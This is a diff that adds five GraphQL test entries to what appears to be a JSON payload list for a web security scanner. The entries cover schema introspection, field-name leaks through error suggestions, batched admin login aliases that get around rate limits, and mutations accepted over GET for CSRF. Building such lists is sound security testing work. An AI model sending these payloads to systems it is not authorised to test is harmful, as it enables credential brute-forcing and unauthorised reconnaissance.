@@ -38,5 +38,55 @@
     "encoding": "json",
     "expected_signal": "bounded deep query accepted",
     "verify": "observe response time and errors; low volume"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "graphql endpoint",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{__schema{queryType{name} mutationType{name} types{name kind}}}",
+    "encoding": "none",
+    "expected_signal": "full introspection enabled: complete schema recovered",
+    "verify": "baseline vs payload differential; confirm with the paired control variant"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "graphql endpoint (blind introspection)",
+    "tech": "graphql",
+    "waf": "generic",
+    "payload": "{__schema{types{name}}}",
+    "encoding": "none",
+    "expected_signal": "suggestion/error-based schema recovery when full introspection is disabled but field suggestions leak",
+    "verify": "baseline vs payload differential; confirm with the paired control variant"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "graphql endpoint",
+    "tech": "graphql",
+    "waf": "generic",
+    "payload": "{useTypo}",
+    "encoding": "none",
+    "expected_signal": "did-you-mean suggestions reveal valid field names",
+    "verify": "baseline vs payload differential; confirm with the paired control variant"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "graphql endpoint (batching)",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{a:login(user:\"admin\"){token} b:login(user:\"admin\"){token} c:login(user:\"admin\"){token}}",
+    "encoding": "none",
+    "expected_signal": "batched aliases each execute: rate-limit/auth-attempt controls bypassed per-batch",
+    "verify": "baseline vs payload differential; confirm with the paired control variant"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "graphql GET mutation",
+    "tech": "graphql",
+    "waf": "generic",
+    "payload": "mutation{__typename}",
+    "encoding": "none",
+    "expected_signal": "mutation accepted over GET: CSRF-able state-change surface (pair with a benign mutation on your own account)",
+    "verify": "baseline vs payload differential; confirm with the paired control variant"
   }
 ]
